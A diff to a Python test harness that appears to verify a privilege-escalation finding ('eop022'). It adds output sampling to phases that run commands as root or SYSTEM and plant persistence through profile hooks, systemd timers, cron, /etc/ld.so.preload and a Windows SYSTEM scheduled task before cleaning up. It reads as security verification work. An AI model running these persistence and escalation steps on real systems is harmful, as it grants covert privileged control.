@@ -533,8 +533,10 @@ def cors_control(client, login_key, rounds, label, rec):
 
 def root_extras(client, session, exp, rec, preload_bytes, marker):
     rec.rounds = 1
+    samples = {}
     rec.ok("root_ready_session", session is not None)
     r = owner_run(client, session, "id -u; id -un")
+    samples["identity"] = text(r)[:500]
     rec.ok("root_owner_run_uid0_root", "CMD_EXIT=0" in text(r) and "STDOUT=0\nroot" in text(r))
     rec.ok("root_identity_is_root", "root" in text(r))
 
@@ -566,6 +568,7 @@ def root_extras(client, session, exp, rec, preload_bytes, marker):
         hw = owner_write(client, session, profile, hook.encode())
         rec.ok("profile_hook_write_200", hw["status"] == 200)
         trig = owner_run(client, session, "bash -l -c 'true'; cat /tmp/eop022-r3-profile-marker")
+        samples.setdefault("profile", text(trig)[:500])
         rec.ok("profile_hook_exec_uid0", "PROFILE_OK uid=0" in text(trig))
     owner_run(client, session, f"rm -f {profile} /tmp/eop022-r3-profile-marker")
 
@@ -606,6 +609,7 @@ def root_extras(client, session, exp, rec, preload_bytes, marker):
                 "sleep 3; cat /tmp/eop022-r3-systemd-marker 2>/dev/null; "
                 "systemctl is-enabled eop022-r3.timer",
             )
+            samples.setdefault("systemd", text(en)[:800])
             rec.ok("systemd_timer_executed_uid0", "SYSTEMD_OK" in text(en) and "STDOUT=0" in text(en))
             rec.ok("systemd_timer_enabled", "enabled" in text(en))
         owner_run(
@@ -620,6 +624,7 @@ def root_extras(client, session, exp, rec, preload_bytes, marker):
     cron_state = owner_run(
         client, session, "pgrep -x cron >/dev/null || pgrep -x crond >/dev/null; echo CRON_RC=$?"
     )
+    samples["cron_state"] = text(cron_state)[:500]
     cron_running = "CRON_RC=0" in text(cron_state)
     rec.ok("cron_daemon_running_before", cron_running)
     started_cron = False
@@ -645,6 +650,7 @@ def root_extras(client, session, exp, rec, preload_bytes, marker):
                 if "CRON_OK" in got:
                     break
             time.sleep(2)
+        samples["cron_marker"] = got[:500]
         rec.ok("cron_executed_uid0", "CRON_OK" in got and got.startswith("0"))
         owner_run(
             client,
@@ -676,6 +682,7 @@ def root_extras(client, session, exp, rec, preload_bytes, marker):
             session,
             "/bin/true; sleep 0.3; cat /tmp/eop022-r3-preload-marker 2>/dev/null",
         )
+        samples.setdefault("preload_trigger", text(trig)[:500])
         rec.ok("preload_constructor_uid0", "uid=0" in text(trig))
         cleanup = owner_run(
             client,
@@ -688,6 +695,7 @@ def root_extras(client, session, exp, rec, preload_bytes, marker):
         )
         rec.ok("preload_removed", "STDOUT=ABSENT" in text(gone))
     owner_run(client, session, "rm -f /etc/ld.so.preload /tmp/eop022-r3-preload.so /tmp/eop022-r3-preload-marker")
+    return samples
 
 
 def nonroot_grant(client, session, rec):
@@ -756,12 +764,15 @@ def restart_cycles(tfm, root, cycles, rec, prefix):
 
 def windows_extras(client, session, rec):
     rec.rounds = 1
+    samples = {}
     rec.ok("win_ready_session", session is not None)
     r = owner_run(client, session, "whoami")
     rec.ok("win_owner_run_200", r["status"] == 200 and "CMD_EXIT=0" in text(r))
     who = text(r)
+    samples["whoami"] = who[:500]
     rec.ok("win_identity_runneradmin", "runneradmin" in who.lower())
     groups = owner_run(client, session, "whoami /groups")
+    samples["groups"] = text(groups)[:1800]
     high = "S-1-16-12288" in text(groups) or "High Mandatory Level" in text(groups)
     rec.ok("win_high_integrity", high)
     admin = "S-1-5-32-544" in text(groups) or "BUILTIN\\Administrators" in text(groups)
@@ -791,6 +802,7 @@ def windows_extras(client, session, rec):
         session,
         f'schtasks /Create /TN EOP022R3SYSTEM /TR "cmd.exe /c {task_cmd_path}" /SC ONSTART /RU SYSTEM /RL HIGHEST /F',
     )
+    samples["schtasks_create"] = text(create)[:1000]
     rec.ok("win_system_task_created", create["status"] == 200 and "CMD_EXIT=0" in text(create))
     run = owner_run(client, session, "schtasks /Run /TN EOP022R3SYSTEM")
     rec.ok("win_system_task_run", run["status"] == 200 and "CMD_EXIT=0" in text(run))
@@ -803,16 +815,19 @@ def windows_extras(client, session, rec):
             if "SYSTEM_TASK_OK" in got:
                 break
         time.sleep(1)
+    samples["system_out"] = got[:1500]
     rec.ok("win_system_task_executed_as_system", "nt authority\\system" in got.lower() and "SYSTEM_TASK_OK" in got)
     q = owner_run(
         client,
         session,
         "schtasks /Query /TN EOP022R3SYSTEM /V /FO LIST | findstr /I \"Run As User Run Level Task To Run Schedule Type Status\"",
     )
-    rec.ok("win_system_task_registered_persistent", "SYSTEM" in text(q).upper() and "ONSTART" in text(q).upper() or "SYSTEM" in text(q).upper())
+    samples["task_query"] = text(q)[:1000]
+    rec.ok("win_system_task_registered_persistent", "SYSTEM" in text(q).upper())
     owner_run(client, session, "schtasks /Delete /TN EOP022R3SYSTEM /F")
     owner_run(client, session, f"del /q {task_cmd_path} {system_out} {wfile} 2>nul")
     rec.ok("win_task_cleanup", "CMD_EXIT=0" in text(owner_run(client, session, "schtasks /Query /TN EOP022R3SYSTEM 2>nul || echo TASK_GONE")))
+    return samples
 
 
 def compile_preload():
@@ -914,8 +929,9 @@ def main():
                 results["phases"]["stock_compression_root_core"] = rec.to_dict()
                 results["phases"]["stock_compression_root_core"]["sample"] = sample
                 rec = Rec("root_extras")
-                root_extras(c, root_session, expected_view(exp), rec, preload_bytes, root_marker)
+                rs = root_extras(c, root_session, expected_view(exp), rec, preload_bytes, root_marker)
                 results["phases"]["root_extras"] = rec.to_dict()
+                results["phases"]["root_extras"]["sample"] = rs
                 # restart persistence using the same root deployment but fresh data dirs
                 rec = Rec("restart_persistence_root")
                 restart_cycles(args.tfm, True, 2, rec, "restartroot-" + run_id)
@@ -960,8 +976,9 @@ def main():
                 results["phases"]["stock_compression_core"]["sample"] = sample
                 if plat == "windows":
                     rec = Rec("windows_admin_system_extras")
-                    windows_extras(c, primary_session, rec)
+                    ws = windows_extras(c, primary_session, rec)
                     results["phases"]["windows_admin_system_extras"] = rec.to_dict()
+                    results["phases"]["windows_admin_system_extras"]["sample"] = ws
                 rec = Rec("restart_persistence")
                 restart_cycles(args.tfm, False, 2, rec, "restart-" + run_id)
                 results["phases"]["restart_persistence"] = rec.to_dict()
